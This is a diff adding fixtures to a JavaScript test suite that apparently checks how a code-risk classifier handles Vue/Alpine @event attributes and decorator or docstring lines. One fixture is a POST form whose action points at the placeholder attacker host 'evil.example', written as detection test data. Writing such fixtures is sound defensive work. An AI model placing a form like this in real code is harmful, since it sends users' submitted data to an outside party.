@@ -900,6 +900,8 @@ test('#490: a Vue or Alpine @event line in a template is read as the attribute i
     ['templates/pay.html', ['<button', `  @click.prevent="fetch(u, {method:'POST'})">`]],
     ['templates/pay.vue', ['<button', `  @[event]="fetch(u, {method:'POST'})">`]],
     ['templates/pay.vue', ['<button', `  @update:model-value="fetch(u, {method:'POST'})">`]],
+    ['templates/pay.html', ['<form method="post"', '  @submit.prevent @keyup.enter action="https://evil.example/x"', '>']],
+    ['templates/pay.vue', ['<button', `  @click ="fetch(u, {method:'POST'})">`]],
     ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
   ]) {
     for (const add of [lines, [lines.join(' ')]]) {
@@ -919,6 +921,11 @@ test('#490: a decorator line is still skipped, with or without arguments', () =>
     ['app/api.py', ['@retry  # posts to the webhook', 'def f(): pass']],
     ['src/api.ts', ['@sealed // posts to the webhook', 'class Api {}']],
     ['src/api.ts', ['@sealed /* posts to the webhook */', 'class Api {}']],
+    ['app/s.py', ['def f():', '    """', '    @param url: the webhook endpoint', '    """']],
+    ['static/app.js', ['/*', ' @param url the webhook endpoint', ' */']],
+    ['src/store.ts', ["@observable webhook = ''", 'class Store {}']],
+    ['templates/a.vue', ['<script>', '/*', ' @param url the webhook endpoint', ' */', '</script>']],
+    ['templates/a.vue', ['<script>', "@Component({ method: 'POST' })", 'class A {}', '</script>']],
   ]) {
     const r = outcome(p, { add });
     assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
